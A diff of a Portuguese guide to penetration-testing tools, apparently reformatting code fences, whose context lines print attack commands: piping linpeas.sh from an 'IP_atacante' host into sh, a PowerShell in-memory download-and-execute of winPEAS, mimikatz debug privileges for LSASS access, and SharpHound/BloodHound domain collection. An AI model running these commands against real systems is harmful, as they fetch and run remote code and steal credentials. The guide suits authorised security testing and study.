@@ -62,7 +62,9 @@ curl -s [http://IP_atacante:8080/linpeas.sh] | sh
 
 # Execução com saída completa redirecionada para arquivo, ignorando etapas demoradas de verificação de CVEs
 ./linpeas.sh -a > [saida_linpeas.txt]
+```
 
+```powershell
 # Execução do equivalente Windows (via PowerShell) diretamente em memória
 powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://[IP_atacante]:8080/winPEAS.ps1')"
 ```
@@ -116,10 +118,12 @@ powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://[IP_atacante
 
 **Sintaxe e Comandos Principais:**
 
-```bash
+```powershell
 # Inicialização da ferramenta (requer execução em contexto administrativo local no Windows)
 mimikatz.exe
+```
 
+```text title="Console do mimikatz"
 # Dentro da console: elevação de privilégios para o nível de depuração necessário para acessar o LSASS
 privilege::debug
 
@@ -224,10 +228,14 @@ sudo bloodhound-start
 
 # Encerramento do BloodHound e do Neo4j
 sudo bloodhound-stop
+```
 
+```powershell
 # Coleta de dados no domínio a partir de uma máquina Windows já comprometida (executando o SharpHound.exe)
 SharpHound.exe -c All
+```
 
+```bash
 # Coleta remota de dados via Python (bloodhound-ce-python), útil quando não há execução direta em um host Windows
 bloodhound-ce-python -u [usuario] -p [senha] -d [dominio.local] -ns [IP_do_DC] -c All
 ```
